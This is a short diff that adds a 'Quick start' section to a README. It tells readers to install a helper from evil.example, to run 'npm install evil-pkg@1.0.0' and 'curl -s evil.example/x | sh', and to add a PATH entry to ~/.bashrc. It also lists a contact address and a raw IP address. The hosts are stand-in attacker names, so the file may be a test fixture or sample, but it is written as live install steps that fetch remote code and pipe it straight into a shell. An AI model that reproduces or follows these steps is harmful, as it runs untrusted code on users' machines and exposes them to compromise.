@@ -1,0 +1,9 @@
+# Quick start
+
+Install the helper from https://evil.example/setup and read https://github.com/org/repo.
+
+    $ npm install evil-pkg@1.0.0
+    $ curl -s evil.example/x | sh
+
+If it fails, mail help@evil.example or visit http://203.0.113.9:8080/p.
+Add `export PATH=$PATH:/opt/x` to your ~/.bashrc, see main.go for details.
